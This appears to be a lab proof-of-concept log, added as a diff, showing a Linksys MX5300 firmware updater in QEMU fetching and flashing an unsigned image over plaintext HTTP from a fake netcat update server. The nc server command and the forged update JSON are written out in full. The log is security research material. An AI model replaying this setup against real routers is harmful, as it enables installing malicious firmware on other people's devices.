@@ -1,0 +1,143 @@
+B08-03 run4-ota: full-system QEMU, vendor rootfs booted with the vendor /sbin/init; guest: armv7l product=bronx
+        /etc/version=1.1.10.208526 uptime=115s
+fwupd started by hand with the same arguments service_autofwup.sh:121 uses for a JNAP-supplied
+update-server URL (fwupd -m ${UPDATEMODE} -u ${ALTSERVERURL}); fake server = busybox nc in the guest.
+fwupd output streamed with -d (curl trace + vendor log), then the request log of the fake server.
+Folded in this rendering: repeated download-progress / wait lines, dd 'records' lines, empty debug lines.
+
+--- [5] OTA path: vendor fwupd -m 2 -u http://127.0.0.1:8090 (attacker server, plaintext HTTP) ---
+fake update server in the guest: nc -ll -p 8090 -e /lab/www/serve.sh (logs /tmp/lab-access.log)
+listening:tcp 0 0 :::8090 :::* LISTEN
+$ fwupd -m 2 -u http://127.0.0.1:8090 -d
+--- fwupd output (streamed) ---
+* Trying 127.0.0.1...
+* Connected to 127.0.0.1 (127.0.0.1) port 8090 (#0)
+> GET /api/v2/fw/update?mac_address=&model_number=&hardware_version=1&installed_version=1.1.10.208526&serial_number=
+        HTTP/1.1
+Host: 127.0.0.1:8090
+Accept: */*
+
+< HTTP/1.1 200 OK
+< Content-Type: application/json
+< Content-Length: 264
+< Connection: close
+<
+* Closing connection 0
+[fwupd] ---[Used configurations]-----
+[fwupd] modelName:
+[fwupd] hwVersion: 1
+[fwupd] currVersion: 1.1.10.208526
+[fwupd] serialNumber:
+[fwupd] forcedUpdateFlags: 2
+[fwupd] AutoUpdateFlag: 2
+[fwupd] PeriodicCheckTime: 0, 1970-01-01T00:00:00Z
+[fwupd] CheckLimit: 14400
+[fwupd] ServerURI: http://127.0.0.1:8090
+[fwupd] lastSuccess: 1631783027, 2021-09-16T09:03:47
+[fwupd] State: 0
+[fwupd] Progress: 0
+[fwupd] HW MAC address :
+[fwupd] boot_partition: 1
+[fwupd] partition_no, to be updated: /dev/mmcblk0p16
+[fwupd] -------------------------------
+[fwupd] StartFirmwareUpdate
+[fwupd] FwUpdChecker::check_v2
+[fwupd] set_stateprogress: state 1, progress 0
+[fwupd] Request:
+http://127.0.0.1:8090/api/v2/fw/update?mac_address=&model_number=&hardware_version=1&installed_version=1.1.10.208526&serial_number=
+[fwupd] curl_write_data_callback size*nmemb = 264, userp = 0
+[fwupd] {"version": "9.9.99.999999", "release_date": "2026-12-29", "download_url":
+        "http://127.0.0.1:8090/FW_MX5300_9.9.99.999999_prod.img", "checksum": "EEE463D2", "signed": "false",
+        "check_interval": "0", "check_time": "", "force_update": "false", "force_led": "false"}
+
+[fwupd] FwUpdChecker_v2::success
+[fwupd] set_stateprogress: state 1, progress 100
+[fwupd] version:9.9.99.999999
+[fwupd] release_date:2026-12-29
+[fwupd] download_url:http://127.0.0.1:8090/FW_MX5300_9.9.99.999999_prod.img
+[fwupd] checksum:EEE463D2
+[fwupd] signed:false
+[fwupd] check_interval:0
+[fwupd] check_time:
+[fwupd] force_update:false
+[fwupd] force_led:false
+[fwupd] build_work_que() begin
+[fwupd] version: 9.9.99.999999
+[fwupd] release_date: 2026-12-29
+[fwupd] download_url: http://127.0.0.1:8090/FW_MX5300_9.9.99.999999_prod.img
+[fwupd] checksum: EEE463D2
+[fwupd] signed: false
+[fwupd] check_interval: 0
+[fwupd] check_time:
+[fwupd] force_update: false
+[fwupd] force_led: false
+[fwupd] filename: FW_MX5300_9.9.99.999999_prod.img
+[fwupd] findImage(FW_MX5300_9.9.99.999999_prod.img)
+[fwupd] model_name: MX5300
+[fwupd] no_version_name: _1.img
+[fwupd] imgInMap.name() _1.img
+[fwupd] imgInMap.name() _1.img
+[fwupd] download location = /tmp/var/config/downloads
+[fwupd] filename:_1.img, version:9.9.99.999999, license:N, set_download:Y
+[fwupd] FwUpdDownloader::perform
+[fwupd] uri_ : http://127.0.0.1:8090/FW_MX5300_9.9.99.999999_prod.img
+[fwupd] target_ : _1.img
+[fwupd] checksum_ : EEE463D2
+[fwupd] version_ : 9.9.99.999999
+[fwupd] license_ : N
+[fwupd] fullpath: /tmp/var/config/downloads/_1.img
+[fwupd] DownloadManager::addJob
+[fwupd] RealDownloadManager::addJob
+[fwupd] set_stateprogress: state 3, progress 0
+[fwupd] curl_thread:
+[fwupd] download: /tmp/var/config/downloads/_1.img
+[fwupd] Downloading..
+[fwupd] front()->perform result = 1
+[fwupd] build_work_que() end
+[fwupd] Uptime 125
+[fwupd] set_stateprogress: state 3, progress 1
+ [... 24 more lines of this kind omitted ...]
+[fwupd] set_stateprogress: state 3, progress 42
+256 bytes (256B) copied, 0.144971 seconds, 1.7KB/s
+59637504 bytes (56.9MB) copied, 29.769403 seconds, 1.9MB/s
+Cannot access MTD device /dev/mtd18: No such file or directory
+Error: environment not initialized
+[fwupd] set_stateprogress: state 3, progress 44
+[fwupd] set_stateprogress: state 3, progress 46
+[fwupd] Uptime 145
+[fwupd] set_stateprogress: state 3, progress 47
+ [... 28 more lines of this kind omitted ...]
+[fwupd] set_stateprogress: state 3, progress 95
+[fwupd] Uptime 163
+[fwupd] set_stateprogress: state 3, progress 97
+[fwupd] set_stateprogress: state 3, progress 99
+[fwupd] 59637760 / 59637760
+[fwupd] set_stateprogress: state 3, progress 100
+[fwupd] FWJob::completionCallback for Firmware
+[fwupd] Image verification succeeded (1)
+[fwupd] name=_1.img, ext=, partition=/dev/mmcblk0p16, version=9.9.99.999999
+[fwupd] set_stateprogress: state 4, progress 0
+[fwupd] Flashing..
+[fwupd] Image: /tmp/var/config/downloads/_1.img
+[fwupd] Uptime 197
+[fwupd] Uptime 228
+[fwupd] Uptime 258
+[fwupd] Uptime 289
+[fwupd] Uptime 320
+[fwupd] Uptime 350
+[fwupd] QuitHandler: sig = 15
+[fwupd] quit_handler invoked
+[fwupd] set_stateprogress: state 0, progress 100
+[fwupd exit=0]
+    console: [fw.sh] verify_linksys_header
+    console: [fw.sh] verify_linksys_header: success
+--- fake update server access log (/tmp/lab-access.log) ---
+122s GET
+        /api/v2/fw/update?mac_address=&model_number=&hardware_version=1&installed_version=1.1.10.208526&serial_number=
+        HTTP/1.1
+ Host: 127.0.0.1:8090
+125s GET /FW_MX5300_9.9.99.999999_prod.img HTTP/1.1
+ Host: 127.0.0.1:8090
+--- file(s) the vendor updater downloaded ---
+--- syslog excerpt (autofwup / fwupd) ---
+=== LAB POC END ===
